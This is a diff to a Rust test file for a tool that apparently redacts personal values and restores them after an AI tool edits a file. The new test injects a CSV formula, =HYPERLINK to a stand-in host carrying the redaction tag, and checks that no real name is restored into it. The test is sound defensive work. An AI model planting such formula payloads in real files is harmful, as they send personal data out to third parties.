@@ -150,6 +150,28 @@ fn a_csv_value_with_a_comma_and_quotes_comes_back_in_its_cell() {
     assert_eq!(cells, ["owner", "city", value, "Porto", "added", "row"]);
 }
 
+/// C39 (owner decision: option A): a formula cell the AI tool added keeps
+/// its tag, so a restored value cannot be sent out by the formula.
+#[test]
+fn a_tag_inside_a_csv_formula_cell_is_not_restored() {
+    let body = "owner,city\nAna Lima,Porto\n";
+    let (_, restored, _, _dir) = round_trip("people.csv", body, "Ana Lima", |text| {
+        let tag = text.lines().nth(1).unwrap().split(',').next().unwrap();
+        format!("{text}\"=HYPERLINK(\"\"http://x/?\"\"&\"\"{tag}\"\")\",y\n")
+    });
+    let mut lines = restored.lines();
+    assert_eq!(lines.nth(1), Some("Ana Lima,Porto"));
+    let formula = lines.next().unwrap();
+    assert!(
+        !formula.contains("Ana Lima"),
+        "restored into a formula: {formula}"
+    );
+    assert!(
+        formula.contains("[RDT"),
+        "the formula keeps its tag: {formula}"
+    );
+}
+
 #[test]
 fn a_json_value_with_quotes_and_a_backslash_comes_back_as_valid_json() {
     let value = "O\"Neil \\ Co";
